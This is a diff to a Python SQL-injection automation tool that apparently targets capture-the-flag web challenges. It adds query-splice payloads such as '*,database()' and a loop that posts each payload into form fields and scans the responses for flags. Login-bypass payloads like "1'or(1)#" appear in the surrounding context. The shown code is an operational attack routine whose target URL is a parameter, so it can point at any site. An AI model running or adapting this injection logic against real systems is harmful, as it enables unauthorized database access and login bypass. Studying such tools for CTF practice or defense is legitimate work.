@@ -97,6 +97,13 @@ LOGIN_BYPASS_PAYLOADS: tuple[str, ...] = (
     "1'or(1)#",
 )
 
+EXPRESSION_SPLICE_PAYLOADS: tuple[str, ...] = (
+    "*,1",
+    "*,flag",
+    "*,database()",
+    "1,2",
+)
+
 
 class ManualAbort(Exception):
     """Raised when the manual fallback must stop (cancel, deadline, limit)."""
@@ -573,6 +580,37 @@ def _try_post_login_bypass(
             injection_parameters=["POST 响应"],
             flags=baseline_flags,
         )
+    if re.search(r"\bArray\s*\(", baseline_body):
+        log("[手注] 检测到数组输出，尝试查询拼接 payload。")
+        for field, label in labels:
+            for payload in EXPRESSION_SPLICE_PAYLOADS:
+                try:
+                    _, _, body = session.post(
+                        target_url,
+                        build(field, payload),
+                        content_type,
+                    )
+                except ManualAbort:
+                    raise
+                except ManualQueryError as exc:
+                    log(f"[手注] {label} / 查询拼接失败：{exc}")
+                    continue
+                flags = _response_flags(session, body, flag_re)
+                if flags:
+                    display = label.replace(" (POST)", " (POST, 查询拼接)").replace(
+                        " (JSON)", " (JSON, 查询拼接)"
+                    )
+                    log(
+                        f"[手注] 查询拼接命中：{label}；payload：{payload!r}；"
+                        f"flag：{', '.join(flags)}"
+                    )
+                    return ManualWafResult(
+                        injection_found=True,
+                        dbms="MySQL",
+                        injection_parameters=[display],
+                        flags=flags,
+                    )
+        log("[手注] 查询拼接未命中。")
     lowered = baseline_body.lower()
     looks_like_login = any(hint in lowered for hint in LOGIN_HINTS) or any(
         name.lower() in LOGIN_FIELD_NAMES for name in field_names
